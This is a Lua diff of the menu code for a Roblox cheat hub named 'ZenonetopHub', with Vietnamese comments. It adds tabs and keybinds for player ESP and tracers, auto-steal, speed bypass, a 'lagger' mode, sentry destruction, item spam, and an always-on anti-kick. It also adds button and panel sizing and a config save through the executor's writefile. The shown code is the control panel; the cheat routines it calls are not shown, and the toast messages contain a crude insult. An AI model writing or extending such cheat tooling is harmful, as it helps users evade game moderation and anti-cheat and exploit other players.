+ local b = Instance.new("TextButton")
+ b.Size = UDim2.new(0, 88, 0, 28)
+ b.Position = UDim2.new(1, -96, 0.5, -14)
+ b.BackgroundColor3 = C.box
+ b.TextColor3 = C.text
+ b.TextSize = 12
+ b.Font = Enum.Font.GothamBold
+ b.AutoButtonColor = false
+ b.Parent = r
+ corner(b, 7)
+ local function refresh()
+ local k = St.keys and St.keys[keyId]
+ if not k or k == Enum.KeyCode.Unknown then
+ b.Text = "None"
+ else
+ b.Text = tostring(k.Name or k)
+ end
+ end
+ refresh()
+ local listening = false
+ local function startListen()
+ if listening then return end
+ listening = true
+ b.Text = "..."
+ b.BackgroundColor3 = C.accent
+ local conn
+ conn = UIS.InputBegan:Connect(function(inp, gp)
+ if inp.UserInputType ~= Enum.UserInputType.Keyboard then return end
+ local code = inp.KeyCode
+ if code == Enum.KeyCode.Escape then
+ -- keep current
+ listening = false
+ b.BackgroundColor3 = C.box
+ refresh()
+ if conn then conn:Disconnect() end
+ return
+ end
+ if code == Enum.KeyCode.Backspace or code == Enum.KeyCode.Delete then
+ St.keys[keyId] = nil
+ else
+ St.keys[keyId] = code
+ end
+ listening = false
+ b.BackgroundColor3 = C.box
+ refresh()
+ pcall(saveCfg)
+ if conn then conn:Disconnect() end
+ end)
+ end
+ b.MouseButton1Click:Connect(startListen)
+ b.Activated:Connect(startListen)
+	end
+	keyRowTab("Drop", "Drop", 2)
+	keyRowTab("TP Down", "TPDown", 3)
+	keyRowTab("Insta Reset", "InstaReset", 4)
+	keyRowTab("Destroy Sentry", "DestroySentry", 5)
+	keyRowTab("Auto Steal (toggle)", "AutoSteal", 6)
+	local hint = Instance.new("TextLabel")
+	hint.Size = UDim2.new(1, -16, 0, 40)
+	hint.BackgroundTransparency = 1
+	hint.Text = "Bam nut → nhan phim de gan\nBackspace/Delete = None | Esc = huy"
+	hint.TextColor3 = C.textDim
+	hint.TextSize = 11
+	hint.Font = Enum.Font.Gotham
+	hint.TextWrapped = true
+	hint.TextXAlignment = Enum.TextXAlignment.Left
+	hint.Parent = pageKeys
+	hint.LayoutOrder = 20
+end
+
+----------------------------------------------------------------
+-- ESP TAB
+----------------------------------------------------------------
+section(pageESP, "* — ESP", 1)
+toggleNamed(pageESP, "Player ESP", St.esp, setESP, 2, "esp")
+toggleNamed(pageESP, "Tracker / Tracer", St.tracer, setTracer, 3, "tracer")
+toggleNamed(pageESP, "Anti Lag", St.antiLag, setAntiLag, 4, "antiLag")
+
+
+----------------------------------------------------------------
+-- SPAM TAB
+----------------------------------------------------------------
+section(pageSpam, "* — AUTO SPAM (khong auto-equip)", 1)
+toggleNamed(pageSpam, "Spam Laser Cape", St.spamLaser, setSpamLaser, 2, "spamLaser")
+toggleNamed(pageSpam, "Spam Paintball Gun", St.spamPaint, setSpamPaint, 3, "spamPaint")
+
+section(pageCounter, "* — COUNTER (auto equip / activate)", 1)
+toggleNamed(pageCounter, "Auto Laser Cape", St.counterLaser == true, setCounterLaser, 2, "counterLaser")
+toggleNamed(pageCounter, "Auto Boogie Bomb", St.counterBoogie == true, setCounterBoogie, 3, "counterBoogie")
+toggleNamed(pageCounter, "Auto Swap Body", St.counterSwapBody == true, setCounterSwapBody, 4, "counterSwapBody")
+toggleNamed(pageCounter, "Equip & Activate on Drop", St.equipOnDrop == true, setEquipOnDrop, 5, "equipOnDrop")
+do
+	local info = Instance.new("TextLabel")
+	info.Size = UDim2.new(1, -20, 0, 48)
+	info.BackgroundTransparency = 1
+	info.Text = "Laser Cape / Boogie Bomb / Swap Body: tu cam + Activate.\nOn Drop: sau khi DROP se equip & activate tool counter."
+	info.TextColor3 = C.textDim
+	info.TextSize = 11
+	info.Font = Enum.Font.Gotham
+	info.TextWrapped = true
+	info.TextXAlignment = Enum.TextXAlignment.Left
+	info.Parent = pageCounter
+	info.LayoutOrder = 7
+end
+
+
+local spamInfo = row(pageSpam, 48, 4)
+local spamTxt = Instance.new("TextLabel")
+spamTxt.Size = UDim2.new(1, -12, 1, 0)
+spamTxt.Position = UDim2.new(0, 6, 0, 0)
+spamTxt.BackgroundTransparency = 1
+spamTxt.Text = "Chi Activate khi dang CAM tool.\nNo tu Equip. Dung cung Tool Aimbot neu can."
+spamTxt.TextColor3 = C.textDim
+spamTxt.TextSize = 10
+spamTxt.Font = Enum.Font.Gotham
+spamTxt.TextXAlignment = Enum.TextXAlignment.Left
+spamTxt.TextYAlignment = Enum.TextYAlignment.Center
+spamTxt.Parent = spamInfo
+
+----------------------------------------------------------------
+-- SETTINGS TAB
+----------------------------------------------------------------
+section(pageSet, "* — MOBILE / LOCK", 1)
+toggleNamed(pageSet, "Mobile Buttons", St.mobileBtns, function(on)
+	St.mobileBtns = on
+	if _G.ZenonetopApplyMobile then _G.ZenonetopApplyMobile() end
+	saveCfg()
+end, 2, "mobileBtns")
+toggleNamed(pageSet, "Show Auto Steal Button", St.showStealBtn ~= false, function(on)
+	St.showStealBtn = on and true or false
+	if _G.ZenonetopRefreshStealBtn then pcall(_G.ZenonetopRefreshStealBtn) end
+	-- nếu ON show mà chưa có nút → rebuild
+	if St.showStealBtn and (not actRefs or not actRefs.steal) and _G.ZenonetopApplyMobile then
+ pcall(_G.ZenonetopApplyMobile)
+	end
+	saveCfg()
+end, 2.5, "showStealBtn")
+toggleNamed(pageSet, "Show Panel TP", St.showTPPanel ~= false, function(on)
+	St.showTPPanel = on and true or false
+	local g = PlayerGui:FindFirstChild("ZenonetopHubbTP")
+	if g then g.Enabled = St.showTPPanel end
+	saveCfg()
+end, 25, "showTPPanel")
+toggleNamed(pageSet, "Show Panel Lagger", St.showLaggerPanel == true, function(on)
+	if _G.ZenonetopSetLaggerPanel then _G.ZenonetopSetLaggerPanel(on) else St.showLaggerPanel = on; saveCfg() end
+end, 25.1, "showLaggerPanel")
+toggleNamed(pageSet, "Show Panel Speed Bypass", St.showSpeedBypassPanel == true, function(on)
+	if _G.ZenonetopSetSpeedBypassPanel then _G.ZenonetopSetSpeedBypassPanel(on) else St.showSpeedBypassPanel = on; saveCfg() end
+end, 25.3, "showSpeedBypassPanel")
+-- Panel GUI size (to/nhỏ + rộng) dưới các panel
+do
+	local r = row(pageSet, 38, 25.4)
+	local t = Instance.new("TextLabel")
+	t.Size = UDim2.new(0.45, 0, 1, 0)
+	t.Position = UDim2.new(0, 12, 0, 0)
+	t.BackgroundTransparency = 1
+	t.Text = "Panels Scale %"
+	t.TextColor3 = C.text
+	t.TextSize = 12
+	t.Font = Enum.Font.Gotham
+	t.TextXAlignment = Enum.TextXAlignment.Left
+	t.Parent = r
+	local val = Instance.new("TextLabel")
+	val.Size = UDim2.new(0, 44, 0, 24)
+	val.Position = UDim2.new(1, -120, 0.5, -12)
+	val.BackgroundTransparency = 1
+	val.Text = tostring(math.floor((St.panelGuiScale or 0.7) * 100)) .. "%"
+	val.TextColor3 = C.text
+	val.TextSize = 12
+	val.Font = Enum.Font.GothamBold
+	val.Parent = r
+	for _, info in ipairs({{"-", -80}, {"+", -44}}) do
+ local b = Instance.new("TextButton")
+ b.Size = UDim2.new(0, 28, 0, 28)
+ b.Position = UDim2.new(1, info[2], 0.5, -14)
+ b.BackgroundColor3 = C.box
+ b.Text = info[1]
+ b.TextColor3 = C.text
+ b.TextSize = 16
+ b.Font = Enum.Font.GothamBold
+ b.AutoButtonColor = false
+ b.Parent = r
+ corner(b, 7)
+ local function fire()
+ St.panelGuiScale = math.clamp((tonumber(St.panelGuiScale) or 1) + (info[1] == "+" and 0.05 or -0.05), 0.6, 1.6)
+ val.Text = tostring(math.floor(St.panelGuiScale * 100)) .. "%"
+ if _G.ZenonetopApplyPanelGuiScale then pcall(_G.ZenonetopApplyPanelGuiScale) end
+ saveCfg()
+ end
+ b.MouseButton1Click:Connect(fire)
+ b.Activated:Connect(fire)
+	end
+end
+do
+	local r = row(pageSet, 38, 25.45)
+	local t = Instance.new("TextLabel")
+	t.Size = UDim2.new(0.45, 0, 1, 0)
+	t.Position = UDim2.new(0, 12, 0, 0)
+	t.BackgroundTransparency = 1
+	t.Text = "Panels Width %"
+	t.TextColor3 = C.text
+	t.TextSize = 12
+	t.Font = Enum.Font.Gotham
+	t.TextXAlignment = Enum.TextXAlignment.Left
+	t.Parent = r
+	local val = Instance.new("TextLabel")
+	val.Size = UDim2.new(0, 44, 0, 24)
+	val.Position = UDim2.new(1, -120, 0.5, -12)
+	val.BackgroundTransparency = 1
+	val.Text = tostring(math.floor((St.panelGuiWidth or 1) * 100)) .. "%"
+	val.TextColor3 = C.text
+	val.TextSize = 12
+	val.Font = Enum.Font.GothamBold
+	val.Parent = r
+	for _, info in ipairs({{"-", -80}, {"+", -44}}) do
+ local b = Instance.new("TextButton")
+ b.Size = UDim2.new(0, 28, 0, 28)
+ b.Position = UDim2.new(1, info[2], 0.5, -14)
+ b.BackgroundColor3 = C.box
+ b.Text = info[1]
+ b.TextColor3 = C.text
+ b.TextSize = 16
+ b.Font = Enum.Font.GothamBold
+ b.AutoButtonColor = false
+ b.Parent = r
+ corner(b, 7)
+ local function fire()
+ St.panelGuiWidth = math.clamp((tonumber(St.panelGuiWidth) or 1) + (info[1] == "+" and 0.05 or -0.05), 0.7, 1.5)
+ val.Text = tostring(math.floor(St.panelGuiWidth * 100)) .. "%"
+ if _G.ZenonetopApplyPanelGuiScale then pcall(_G.ZenonetopApplyPanelGuiScale) end
+ saveCfg()
+ end
+ b.MouseButton1Click:Connect(fire)
+ b.Activated:Connect(fire)
+	end
+end
+toggleNamed(pageSet, "Lock UI", St.guiLock, function(on)
+	St.guiLock = on and true or false
+	-- snapshot positions then save immediately on lock/unlock
+	pcall(function()
+ if Main and Main.Parent then
+ St._mainPos = {Main.Position.X.Scale, Main.Position.X.Offset, Main.Position.Y.Scale, Main.Position.Y.Offset}
+ St.menuOpen = Main.Visible == true
+ end
+ local miniGui = PlayerGui:FindFirstChild("ZenonetopHubFullMini")
+ local mini = miniGui and miniGui:FindFirstChildWhichIsA("TextButton")
+ if mini then
+ St._miniPos = {mini.Position.X.Scale, mini.Position.X.Offset, mini.Position.Y.Scale, mini.Position.Y.Offset}
+ end
+ local mb = PlayerGui:FindFirstChild("ZenonetopHubModeBar")
+ local mf = mb and mb:FindFirstChildWhichIsA("Frame")
+ if mf then
+ St._modeBarPos = {mf.Position.X.Scale, mf.Position.X.Offset, mf.Position.Y.Scale, mf.Position.Y.Offset}
+ end
+ St._btnPos = St._btnPos or {}
+ local function snapHoldersLock(gui)
+ if not gui then return end
+ for _, holder in ipairs(gui:GetChildren()) do
+ if holder:IsA("Frame") or holder:IsA("TextButton") then
+ local key = holder.Name
+ if key and (key:sub(1,2) == "A_" or key:sub(1,2) == "M_") then
+ St._btnPos[key] = {
+ holder.Position.X.Scale, holder.Position.X.Offset,
+ holder.Position.Y.Scale, holder.Position.Y.Offset,
+ holder.Size.X.Offset, holder.Size.Y.Offset,
+ }
+ end
+ end
+ end
+ end
+ snapHoldersLock(PlayerGui:FindFirstChild("ZenonetopHubActionButtons"))
+ snapHoldersLock(PlayerGui:FindFirstChild("ZenonetopHubModeBar"))
+	end)
+	pcall(saveCfg)
+end, 3, "guiLock")
+-- Anti Kick luôn ON — chỉ hiện trạng thái, không OFF được
+do
+	local r = row(pageSet, 32, 4)
+	local lbl = Instance.new("TextLabel")
+	lbl.Size = UDim2.new(1, -16, 1, 0)
+	lbl.Position = UDim2.new(0, 8, 0, 0)
+	lbl.BackgroundTransparency = 1
+	lbl.Text = "Anti Kick · ALWAYS ON"
+	lbl.TextColor3 = Color3.fromRGB(120, 255, 160)
+	lbl.Font = Enum.Font.GothamBold
+	lbl.TextSize = 12
+	lbl.TextXAlignment = Enum.TextXAlignment.Left
+	lbl.Parent = r
+end
+
+section(pageSet, "* — BUTTON SHAPE", 10)
+local shapeRow = row(pageSet, 38, 11)
+for i, name in ipairs({ "Round", "Box", "Square" }) do
+	local b = Instance.new("TextButton")
+	b.Size = UDim2.new(0, 90, 0, 28)
+	b.Position = UDim2.new(0, 12 + (i - 1) * 100, 0.5, -14)
+	b.BackgroundColor3 = (St.btnShape == name) and C.accent or C.box
+	b.Text = name
+	b.TextColor3 = (St.btnShape == name) and Color3.fromRGB(30, 20, 30) or C.text
+	b.TextSize = 12
+	b.Font = Enum.Font.GothamBold
+	b.AutoButtonColor = false
+	b.Parent = shapeRow
+	corner(b, name == "Round" and 14 or (name == "Box" and 6 or 2))
+	local function pickShape()
+ St.btnShape = name
+ -- Áp shape ngay lên MỌI action button
+ pcall(function()
+ if actRefs then
+ for key, e in pairs(actRefs) do
+ if e and e.btn then
+ applyCorner(e.btn, name)
+ applyCornerToChildren(e.btn, name)
+ end
+ end
+ end
+ end)
+ if _G.ZenonetopUpdateMobileVisuals then pcall(_G.ZenonetopUpdateMobileVisuals) end
+ if _G.ZenonetopForceApplyShape then pcall(_G.ZenonetopForceApplyShape, name) end
+ for _, ch in ipairs(shapeRow:GetChildren()) do
+ if ch:IsA("TextButton") then
+ local on = ch.Text == name
+ ch.BackgroundColor3 = on and C.accent or C.box
+ ch.TextColor3 = on and Color3.fromRGB(30, 20, 30) or C.text
+ end
+ end
+ pcall(saveCfg)
+	end
+	b.MouseButton1Click:Connect(pickShape)
+	b.Activated:Connect(pickShape)
+	b.MouseButton1Down:Connect(pickShape)
+end
+
+section(pageSet, "* — BUTTON SIZE", 20)
+function sizeRow(label, key, order)
+	local r = row(pageSet, 38, order)
+	local t = Instance.new("TextLabel")
+	t.Size = UDim2.new(0.4, 0, 1, 0)
+	t.Position = UDim2.new(0, 12, 0, 0)
+	t.BackgroundTransparency = 1
+	t.Text = label
+	t.TextColor3 = C.text
+	t.TextSize = 13
+	t.Font = Enum.Font.Gotham
+	t.TextXAlignment = Enum.TextXAlignment.Left
+	t.Parent = r
+	local val = Instance.new("TextLabel")
+	val.Size = UDim2.new(0, 40, 0, 24)
+	val.Position = UDim2.new(1, -120, 0.5, -12)
+	val.BackgroundTransparency = 1
+	val.Text = tostring(St.btnSizes[key] or 50)
+	val.TextColor3 = C.text
+	val.TextSize = 13
+	val.Font = Enum.Font.GothamBold
+	val.Parent = r
+	local function mk(sign, x)
+ local b = Instance.new("TextButton")
+ b.Size = UDim2.new(0, 28, 0, 28)
+ b.Position = UDim2.new(1, x, 0.5, -14)
+ b.BackgroundColor3 = C.box
+ b.Text = sign
+ b.TextColor3 = C.text
+ b.TextSize = 16
+ b.Font = Enum.Font.GothamBold
+ b.AutoButtonColor = false
+ b.Active = true
+ b.ZIndex = 30
+ b.Parent = r
+ corner(b, 7)
+ local function fire()
+ local cur = tonumber(St.btnSizes[key]) or 50
+ cur = math.clamp(cur + (sign == "+" and 5 or -5), 20, 200)
+ St.btnSizes[key] = cur
+ val.Text = tostring(cur)
+ if _G.ZenonetopUpdateMobileVisuals then pcall(_G.ZenonetopUpdateMobileVisuals) end
+ if _G.ZenonetopApplyMobile then pcall(_G.ZenonetopApplyMobile) end
+ -- Speed 3Mode: rebuild để áp chiều cao mới
+ if key == "mode" and _G.ZenonetopBuildV2ModeBar then pcall(_G.ZenonetopBuildV2ModeBar) end
+ saveCfg()
+ end
+ b.MouseButton1Click:Connect(fire)
+ b.Activated:Connect(fire)
+	end
+	mk("-", -80)
+	mk("+", -44)
+end
+sizeRow("All Scale %", "mode", 21) -- reuse mode key for display; actual all scale below
+-- all scale
+local scaleRow = row(pageSet, 38, 22)
+local st = Instance.new("TextLabel")
+st.Size = UDim2.new(0.4, 0, 1, 0)
+st.Position = UDim2.new(0, 12, 0, 0)
+st.BackgroundTransparency = 1
+st.Text = "All Buttons Scale"
+st.TextColor3 = C.text
+st.TextSize = 13
+st.Font = Enum.Font.Gotham
+st.TextXAlignment = Enum.TextXAlignment.Left
+st.Parent = scaleRow
+local scaleVal = Instance.new("TextLabel")
+scaleVal.Size = UDim2.new(0, 48, 0, 24)
+scaleVal.Position = UDim2.new(1, -128, 0.5, -12)
+scaleVal.BackgroundTransparency = 1
+scaleVal.Text = tostring(math.floor(St.btnScale * 100)) .. "%"
+scaleVal.TextColor3 = C.text
+scaleVal.TextSize = 13
+scaleVal.Font = Enum.Font.GothamBold
+scaleVal.Parent = scaleRow
+for _, info in ipairs({ { "-", -80 }, { "+", -44 } }) do
+	local b = Instance.new("TextButton")
+	b.Size = UDim2.new(0, 28, 0, 28)
+	b.Position = UDim2.new(1, info[2], 0.5, -14)
+	b.BackgroundColor3 = C.box
+	b.Text = info[1]
+	b.TextColor3 = C.text
+	b.TextSize = 16
+	b.Font = Enum.Font.GothamBold
+	b.AutoButtonColor = false
+	b.Active = true
+	b.ZIndex = 30
+	b.Parent = scaleRow
+	corner(b, 7)
+	function fire()
+ St.btnScale = math.clamp((tonumber(St.btnScale) or 1) + (info[1] == "+" and 0.05 or -0.05), 0.3, 2.0)
+ scaleVal.Text = tostring(math.floor(St.btnScale * 100)) .. "%"
+ if _G.ZenonetopUpdateMobileVisuals then pcall(_G.ZenonetopUpdateMobileVisuals) end
+ if _G.ZenonetopApplyMobile then pcall(_G.ZenonetopApplyMobile) end
+ -- rebuild V2 bar to pick new scale defaults
+ if _G.ZenonetopBuildV2ModeBar then pcall(_G.ZenonetopBuildV2ModeBar) end
+ saveCfg()
+	end
+	b.MouseButton1Click:Connect(fire)
+	b.Activated:Connect(fire)
+end
+sizeRow("Size: Speed 3Mode", "mode", 22.5)
+sizeRow("Size: Drop", "drop", 23)
+sizeRow("Size: Insta", "insta", 24)
+sizeRow("Size: TP", "tp", 25)
+sizeRow("Size: Sentry", "sentry", 25.5)
+sizeRow("Size: Auto Steal", "steal", 26)
+
+
+section(pageSet, "* — MENU UI SCALE", 28)
+local menuScaleRow = row(pageSet, 36, 29)
+local msl = Instance.new("TextLabel")
+msl.Size = UDim2.new(0.4, 0, 1, 0)
+msl.Position = UDim2.new(0, 10, 0, 0)
+msl.BackgroundTransparency = 1
+msl.Text = "Menu Size"
+msl.TextColor3 = C.text
+msl.TextSize = 12
+msl.Font = Enum.Font.Gotham
+msl.TextXAlignment = Enum.TextXAlignment.Left
+msl.Parent = menuScaleRow
+local msVal = Instance.new("TextLabel")
+msVal.Size = UDim2.new(0, 40, 0, 22)
+msVal.Position = UDim2.new(1, -110, 0.5, -11)
+msVal.BackgroundTransparency = 1
+msVal.Text = tostring(math.floor((St.menuScale or 1) * 100)) .. "%"
+msVal.TextColor3 = C.text
+msVal.TextSize = 12
+msVal.Font = Enum.Font.GothamBold
+msVal.Parent = menuScaleRow
+for _, info in ipairs({{"-", -72}, {"+", -40}}) do
+	local b = Instance.new("TextButton")
+	b.Size = UDim2.new(0, 26, 0, 26)
+	b.Position = UDim2.new(1, info[2], 0.5, -13)
+	b.BackgroundColor3 = C.box
+	b.Text = info[1]
+	b.TextColor3 = C.text
+	b.TextSize = 14
+	b.Font = Enum.Font.GothamBold
+	b.AutoButtonColor = false
+	b.Active = true
+	b.ZIndex = 30
+	b.Parent = menuScaleRow
+	corner(b, 6)
+	function fire()
+ St.menuScale = math.clamp((St.menuScale or 1) + (info[1] == "+" and 0.05 or -0.05), 0.7, 1.3)
+ msVal.Text = tostring(math.floor(St.menuScale * 100)) .. "%"
+ applyMenuScale()
+ saveCfg()
+	end
+	b.MouseButton1Click:Connect(fire)
+	b.Activated:Connect(fire)
+end
+
+section(pageSet, "* — RESET", 30)
+actionBtn(pageSet, "Reset Mobile Positions", C.accent, function()
+	if _G.ZenonetopResetMobilePos then _G.ZenonetopResetMobilePos() end
+	saveCfg()
+end, 31)
+actionBtn(pageSet, "Reset All Settings", C.danger, function()
+	-- full defaults
+	pcall(function() setAntiGummy(true) end)
+	pcall(function() setAntiRagdoll(false) end)
+	pcall(function() setAntiPaint(true) end)
+	pcall(function() setAntiBoogie(true) end)
+	pcall(function() setToolAim(true) end)
+	pcall(function() setInfJump(true) end)
+	pcall(function() setDestroySentry(false) end)
+	pcall(function() setSpeedOn(true) end)
+	pcall(function() setActiveMode("Normal") end)
+	St.dropMode = 2
+	St.instaMode = "V1"
+	St.mobileBtns = true
+	St.showStealBtn = true
+	St.guiLock = false
+	St.btnShape = "Square"
+	St.btnScale = 0.75
+	St.menuScale = 1
+	St.btnSizes = { mode = 50, drop = 50, insta = 50, tp = 50, sentry = 50, steal = 50 }
+	St._btnPos = nil
+	St._modeBarPos = nil
+	St._miniPos = nil
+	St._mainPos = nil
+	St._stealBarPos = nil
+	St._tpMainPos = nil
+	St.stealVer = "V1"
+	St.stealRadius = 60
+	St.stealPause = false
+	St.stealPausePct = 75
+	St.autoSteal = false
+	St.modes = {
+ Normal = { norm = 59, steal = 30, key = Enum.KeyCode.T },
+ Lagger = { norm = 18, steal = 24, key = Enum.KeyCode.Q },
+ Custom = { norm = 33, steal = 33, key = Enum.KeyCode.C },
+	}
+	St.activeMode = "Normal"
+	St.keys = {
+ Drop = Enum.KeyCode.X,
+ TPDown = Enum.KeyCode.F,
+ InstaReset = Enum.KeyCode.Z,
+ DestroySentry = Enum.KeyCode.H,
+	}
+	pcall(function() setESP(false) end)
+	pcall(function() setTracer(false) end)
+	pcall(function() setAntiLag(false) end)
+	pcall(function() setSpamLaser(false) end)
+	pcall(function() setSpamPaint(false) end)
+	if type(setAutoSteal) == "function" then
+ pcall(function() setAutoSteal(false) end)
+	end
+	-- sync toggle UI
+	local defs = {
+ antiGummy = true, antiRagdoll = false, antiPaint = true, antiBoogie = true,
+ toolAim = true, infJump = true, destroySentry = false, speedOn = true,
+ mobileBtns = true, guiLock = false,
+ esp = false, tracer = false, antiLag = false,
+ spamLaser = false, spamPaint = false,
+ autoSteal = false, stealPause = false, showTPPanel = true,
+	}
+	for k, v in pairs(defs) do
+ if ToggleRefs[k] and ToggleRefs[k].set then
+ pcall(function() ToggleRefs[k].set(v) end)
+ end
+	end
+	if _G.ZenonetopResetMobilePos then pcall(_G.ZenonetopResetMobilePos) end
+	if _G.ZenonetopApplyMobile then pcall(_G.ZenonetopApplyMobile) end
+	if _G.ZenonetopRefreshModeCards then pcall(_G.ZenonetopRefreshModeCards) end
+	pcall(applyMenuScale)
+	if _G.ZenonetopSyncAutoSteal then pcall(_G.ZenonetopSyncAutoSteal) end
+	pcall(saveCfg)
+	showToast("RESET ALL ✓ Free Sell La Tuat Ngu Lon")
+end, 32)
+actionBtn(pageSet, "Save Now", C.accent, function()
+	-- snapshot vị trí menu / mini / bar trước khi ghi
+	pcall(function()
+ if Main then
+ St._mainPos = {Main.Position.X.Scale, Main.Position.X.Offset, Main.Position.Y.Scale, Main.Position.Y.Offset}
+ end
+ local mini = PlayerGui:FindFirstChild("ZenonetopHubFullMini")
+ local mb = mini and mini:FindFirstChildWhichIsA("GuiObject")
+ if mb then
+ St._miniPos = {mb.Position.X.Scale, mb.Position.X.Offset, mb.Position.Y.Scale, mb.Position.Y.Offset}
+ end
+ St.menuOpen = Main and Main.Visible == true
+	end)
+	local ok = saveCfg()
+	if ok then
+ showToast("SAVED ✓ Free Sell La Tuat Ngu Lon")
+	else
+ showToast("SAVE FAIL (no writefile?)")
+	end
+end, 33)
+
+----------------------------------------------------------------
+-- MINI + CLOSE (no keybind)
+----------------------------------------------------------------
+local MiniGui = Instance.new("ScreenGui")
+MiniGui.Name = "ZenonetopHubFullMini"
+MiniGui.ResetOnSpawn = false
+MiniGui.IgnoreGuiInset = true
+MiniGui.DisplayOrder = 121
+MiniGui.Parent = PlayerGui
+-- Helper tròn khi menu ẩn (LKZ style) — kéo được, ấn mở menu
+local Mini = Instance.new("TextButton")
+Mini.Size = UDim2.new(0, 110, 0, 36)
+Mini.Position = UDim2.new(0, 14, 0, 90)
+Mini.BackgroundColor3 = Color3.fromRGB(18, 18, 26)
+Mini.Text = "ZENONETOP"
+Mini.TextColor3 = C.accent
+Mini.TextSize = 12
+Mini.Font = Enum.Font.GothamBold
+Mini.Visible = false
+Mini.AutoButtonColor = false
+Mini.Parent = MiniGui
+corner(Mini, 8)
+local miniStroke = Instance.new("UIStroke", Mini)
+miniStroke.Color = C.accent
+miniStroke.Thickness = 2
+miniStroke.Transparency = 0.15
+
+do
+	local dragging, dragStart, startPos, moved
+	Top.InputBegan:Connect(function(input)
+ if St.guiLock then return end
+ if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+ dragging = true
+ dragStart = input.Position
+ startPos = Main.Position
+ input.Changed:Connect(function()
+ if input.UserInputState == Enum.UserInputState.End then
+ dragging = false
+ St._mainPos = {Main.Position.X.Scale, Main.Position.X.Offset, Main.Position.Y.Scale, Main.Position.Y.Offset}
+ St.menuOpen = Main.Visible == true
+ pcall(saveCfg)
+ end
+ end)
+ end
+	end)
+	UIS.InputChanged:Connect(function(input)
+ if dragging and not St.guiLock and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
+ local d = input.Position - dragStart
+ Main.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + d.X, startPos.Y.Scale, startPos.Y.Offset + d.Y)
+ end
+	end)
+end
+do
+	local dragging, dragStart, startPos, moved
+	-- Load vị trí nút đóng/mở đã lưu
+	pcall(function()
+ local p = St._miniPos
+ if type(p) == "table" and p[1] ~= nil then
+ Mini.Position = UDim2.new(p[1], p[2], p[3], p[4])
+ end
+	end)
+	Mini.InputBegan:Connect(function(input)
+ if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+ dragging = true
+ moved = false
+ dragStart = input.Position
+ startPos = Mini.Position
+ end
+	end)
+	UIS.InputChanged:Connect(function(input)
+ if dragging and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
+ local d = input.Position - dragStart
+ if math.abs(d.X) > 5 or math.abs(d.Y) > 5 then moved = true end
+ if moved then
+ Mini.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + d.X, startPos.Y.Scale, startPos.Y.Offset + d.Y)
+ end
+ end
+	end)
+	UIS.InputEnded:Connect(function(input)
+ if input.UserInputType ~= Enum.UserInputType.MouseButton1 and input.UserInputType ~= Enum.UserInputType.Touch then return end
+ if not dragging then return end
+ dragging = false
+ if moved then
+ St._miniPos = {Mini.Position.X.Scale, Mini.Position.X.Offset, Mini.Position.Y.Scale, Mini.Position.Y.Offset}
+ pcall(saveCfg)
+ end
+	end)
+	Mini.MouseButton1Click:Connect(function()
+ if moved then return end -- vừa kéo xong không mở menu
+ St.menuOpen = true
+ saveCfg()
+ if moved then return end
+ openMenu()
+	end)
+end
+
+function openMenu()
+	Main.Visible = true
+	Mini.Visible = false
+	St.menuOpen = true
+	pcall(saveCfg)
+	Main.Size = UDim2.new(0, 0, 0, MH)
+	TS:Create(Main, TweenInfo.new(0.22, Enum.EasingStyle.Back, Enum.EasingDirection.Out), {
+ Size = UDim2.new(0, MW, 0, MH),
+	}):Play()
+end
+function closeMenu()
+	local tw = TS:Create(Main, TweenInfo.new(0.16, Enum.EasingStyle.Quad, Enum.EasingDirection.In), {
+ Size = UDim2.new(0, 0, 0, MH),
+	})
+	tw:Play()
+	tw.Completed:Connect(function()
+ Main.Visible = false
+ St.menuOpen = false
+ pcall(function()
+ if Main and Main.Parent then
+ St._mainPos = {Main.Position.X.Scale, Main.Position.X.Offset, Main.Position.Y.Scale, Main.Position.Y.Offset}
+ end
+ end)
+ Mini.Visible = true
+ Mini.Text = "ZENONETOP"
+ -- Giữ vị trí mini đã lưu; nếu chưa có thì đặt gần chỗ menu
+ pcall(function()
+ local p = St._miniPos
+ if type(p) == "table" and p[1] ~= nil then
+ Mini.Position = UDim2.new(p[1], p[2], p[3], p[4])
+ else
+ Mini.Position = UDim2.new(Main.Position.X.Scale, Main.Position.X.Offset + 8, Main.Position.Y.Scale, Main.Position.Y.Offset)
+ St._miniPos = {Mini.Position.X.Scale, Mini.Position.X.Offset, Mini.Position.Y.Scale, Mini.Position.Y.Offset}
+ end
+ end)
+ pcall(saveCfg)
+	end)
+end
+CloseBtn.Active = true
+CloseBtn.ZIndex = 50
+CloseBtn.MouseButton1Click:Connect(closeMenu)
+CloseBtn.Activated:Connect(closeMenu)
+if Helper then
+	Helper.MouseButton1Click:Connect(closeMenu)
+	pcall(function() Helper.Activated:Connect(closeMenu) end)
+end
+
+----------------------------------------------------------------
+-- MOBILE: 3 mode + Drop + Insta + TP
+----------------------------------------------------------------
+local ModeGui = Instance.new("ScreenGui")
+ModeGui.Name = "ZenonetopHubModeBar"
+ModeGui.ResetOnSpawn = false
+ModeGui.IgnoreGuiInset = true
+ModeGui.DisplayOrder = 2501
+ModeGui.Enabled = false
+ModeGui.Parent = PlayerGui
+
+local ActGui = Instance.new("ScreenGui")
+ActGui.Name = "ZenonetopHubActionButtons"
+ActGui.ResetOnSpawn = false
+ActGui.IgnoreGuiInset = true
+ActGui.DisplayOrder = 2500
+ActGui.Enabled = false
+ActGui.Parent = PlayerGui
+
+local modeRefs = {}
+local actRefs = {}
+
+-- Shape chỉ áp dụng cho ACTION buttons (Drop/Insta/TP/Sentry/Steal).
+-- 3-mode speed (Normal/Lagger/Custom) LUÔN giữ style mặc định (Pill) như video.
+function applyCorner(btn, forceShape)
+	if not btn then return end
+	local shape = forceShape or St.btnShape or "Square"
+	-- Xoá hết UICorner cũ rồi tạo lại (tránh kẹt radius cũ)
+	for _, ch in ipairs(btn:GetChildren()) do
+ if ch:IsA("UICorner") then pcall(function() ch:Destroy() end) end
+	end
+	local rad
+	if shape == "Round" then
+ rad = UDim.new(1, 0) -- tròn
+	elseif shape == "Box" then
+ rad = UDim.new(0, 12) -- bo vừa
+	elseif shape == "Pill" then
+ rad = UDim.new(0, 16)
+	else
+ rad = UDim.new(0, 2) -- Square gần vuông
+	end
+	local c = Instance.new("UICorner")
+	c.Name = "ShapeCorner"
